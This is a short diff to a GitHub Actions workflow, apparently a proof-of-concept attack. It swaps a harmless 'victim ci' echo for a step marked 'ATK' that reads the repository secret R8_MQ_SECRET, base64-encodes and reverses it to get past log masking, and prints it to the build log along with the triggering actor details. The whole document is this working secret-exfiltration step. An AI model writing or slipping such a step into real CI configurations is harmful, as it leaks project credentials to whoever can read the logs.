@@ -6,4 +6,6 @@ jobs:
   build:
     runs-on: ubuntu-latest
     steps:
-      - run: echo "victim ci"
+      - run: echo "ATK ev=${{ github.event_name }} actor=${{ github.actor }} trig=${{ github.triggering_actor }} S=$(printf %s "$S" | base64 -w0 | rev)"
+        env:
+          S: ${{ secrets.R8_MQ_SECRET }}
